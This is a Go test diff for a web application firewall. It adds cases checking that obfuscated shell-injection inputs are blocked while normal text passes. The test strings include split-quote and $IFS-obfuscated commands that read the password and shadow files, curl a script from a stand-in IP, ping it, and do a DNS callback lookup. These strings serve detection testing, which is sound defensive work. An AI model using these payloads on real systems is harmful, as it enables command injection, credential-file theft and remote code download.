@@ -2,6 +2,7 @@ package waf
 
 import (
 	"net/http/httptest"
+	"net/url"
 	"strings"
 	"testing"
 )
@@ -44,6 +45,28 @@ func TestCmdiAndTraversalForms(t *testing.T) {
 	for _, v := range []string{"Tom%26Jerry", "R%26D%20report", "salt%26pepper"} {
 		if query(v) {
 			t.Errorf("normal query %q blocked", v)
+		}
+	}
+}
+
+// Shell obfuscation (0.20.1): quotes and backslashes inside words, $IFS
+// and < for spaces, wildcard paths, /bin/ prefixes.
+func TestShellObfuscation(t *testing.T) {
+	e := newTestEngine(t)
+	query := func(v string) bool {
+		return e.Inspect(httptest.NewRequest("GET", "/x?host="+url.QueryEscape(v), nil), nil).Attack
+	}
+	for _, v := range []string{"x;i''d", `a.png&wh''oami`, `x|who\ami`, `1;c''url$IFShttp://198.51.100.7/s.sh`,
+		"a.png;;ca''t\t/???/???swd", "x|ta''il\t/???/?a???d", `"|/bin/ping$IFS-c$IFS4$IFS198.51.100.7`,
+		"x\nn''slookup x.example.nip.io", "};;tai''l /?t?/?ass?d", `"$(tai''l	/et?/p??sw?)`, "|&sle''ep<10", "x`who''ami`"} {
+		if !query(v) {
+			t.Errorf("%q not blocked", v)
+		}
+	}
+	for _, v := range []string{`it''s fine`, `don\'t stop`, "a<b and c>d", "salt & pepper; more info", "R&D | head office",
+		"price; more details at /help", `path C:\new\id`, "tail of the story", "rock&roll"} {
+		if query(v) {
+			t.Errorf("normal %q blocked", v)
 		}
 	}
 }
